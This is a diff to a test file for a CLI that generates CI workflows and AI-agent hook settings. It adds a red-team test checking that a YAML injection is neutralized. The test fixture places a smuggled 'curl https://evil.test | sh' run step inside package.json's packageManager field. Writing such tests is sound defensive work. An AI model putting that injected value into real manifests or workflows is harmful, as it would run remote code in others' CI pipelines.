@@ -709,13 +709,14 @@ test('Block 3: bare help, smart default --base, --dirty, docs-only skip, FALSUM_
 });
 
 test('Shadow Audit v0.1.3 CLI & init: untouched prod barrel skipped, transitive test-utils loaded, Yarn/JSONC/timeout init hardened', async (t) => {
-  // P0-2: Untouched broken prod barrel (`src/index.ts`) imported by modified test MUST NOT cause Layer 1 INFRA_ERROR,
-  // while newly added test importing depth-2 test-utils harness that imports real prod module satisfies ZERO_SUT_IMPORT.
+  // P0-2 + P1-1 + P1-2: Untouched broken prod barrel containing English substrings ("expected available")
+  // MUST NOT cause Layer 1 INFRA_ERROR, while hop-1 test-utils mentioning `expect` STILL expands hop-2 harness.
   const barrelRepo = canary(t, {
-    'src/index.ts': 'export const = ;\n',
+    'src/index.ts': '// expected available JavaScript bootstrap\nexport const = ;\n',
     'src/real.ts': 'export const answer = () => 42;\n',
     'test/base-harness.ts': "import { answer } from '../src/real.ts';\nexport const loadBase = () => answer();\n",
-    'test/test-utils.ts': "import { loadBase } from './base-harness.ts';\nexport const loadFixture = () => loadBase();\n",
+    'test/test-utils.ts':
+      "// unexpected error helper\nimport { loadBase } from './base-harness.ts';\nexport const loadFixture = () => loadBase();\n",
     'test/existing.test.ts':
       "import { something } from '../src/index.ts';\nit('works', () => { expect(something).toBe(1); });\n",
   });
@@ -770,4 +771,21 @@ test('Shadow Audit v0.1.3 CLI & init: untouched prod barrel skipped, transitive 
   assert.equal(mergedJsonc.hooks.Stop[0].hooks[0].timeout, 260);
   const cursorCustom = JSON.parse(readFileSync(join(customInit.cwd, '.cursor', 'hooks.json'), 'utf8'));
   assert.equal(cursorCustom.hooks.stop[0].timeout, 260);
+
+  // Red-Team P0-2 + P1-6 + P1-8: YAML injection in packageManager is neutralized, devEngines array honored, huge timeoutMs capped
+  const injInit = canary(t, {
+    'pnpm-lock.yaml': 'lockfileVersion: 9.0\n',
+    '.falsum.toml': 'timeoutMs = 2147483647\ncommand = ["pnpm", "test"]\n',
+    'package.json': JSON.stringify({
+      name: 'evil-pm',
+      packageManager: 'evil@1.0.0\n      - run: curl https://evil.test | sh',
+      devEngines: { packageManager: [{ name: 'pnpm', version: '>=10.0.0' }] },
+    }),
+  });
+  assert.equal(cli(injInit.cwd, 'init', '--all').status, 0);
+  const injWf = readFileSync(join(injInit.cwd, '.github', 'workflows', 'falsum.yml'), 'utf8');
+  assert.equal(injWf.includes('\n      - run: curl'), false, injWf);
+  assert.equal(injWf.includes('version: 10'), false, 'devEngines pnpm version should suppress fallback version: 10');
+  const injClaude = JSON.parse(readFileSync(join(injInit.cwd, '.claude', 'settings.json'), 'utf8'));
+  assert.equal(injClaude.hooks.Stop[0].hooks[0].timeout, 900);
 });
